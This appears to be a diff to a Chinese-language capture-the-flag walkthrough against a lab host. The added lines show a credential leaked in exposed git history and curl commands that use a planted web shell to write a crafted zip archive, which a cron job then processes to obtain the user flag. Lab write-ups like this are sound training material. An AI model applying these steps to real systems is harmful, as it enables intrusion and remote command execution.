@@ -23,6 +23,7 @@ Portal 的 Git 元数据可匿名访问。克隆仓库并检查认证文件历�
 ~~~bash
 $ git clone http://portal.variatype.test/.git portal-source
 $ git -C portal-source log --all -p -- auth.php
++    'gitbot' => 'MossyHarborSilverJuniperOrbitQuartz'
 ~~~
 
 历史提交中保留了验证账户的旧凭据。当前版本已将密码哈希移出 Web 文档根目录，因此需要检查 Git 历史对象，而不能只读取当前文件。使用历史凭据登录 Portal，确认 Dashboard 和 Project deliveries 页面可访问。
@@ -92,7 +93,15 @@ with zipfile.ZipFile("validation-job.zip", "w", compression=zipfile.ZIP_DEFLATED
     archive.writestr(member, open("master-light.ttf", "rb").read())
 ~~~
 
-将 `validation-job.zip` 写入 Portal 共享目录，等待 Cron 处理，再从 Portal 下载 `user_proof.txt`。该文件内容就是 Steve 阶段的 User Flag。
+将 `validation-job.zip` 写入 Portal 共享目录。先将归档编码，再通过 Web 执行入口写入共享目录：
+
+~~~bash
+$ base64 -w0 validation-job.zip > archive.b64
+$ ARCHIVE=$(cat archive.b64)
+$ curl -sS -b cookies.txt --data-urlencode "cmd=printf '%s' '$ARCHIVE' | base64 -d > /var/www/portal.variatype.test/public/files/validation-job.zip" http://portal.variatype.test/variatype-shell.php
+~~~
+
+等待 Cron 处理，再从 Portal 下载 `user_proof.txt`。该文件内容就是 Steve 阶段的 User Flag。
 
 ## 从 Steve 到 Root
 
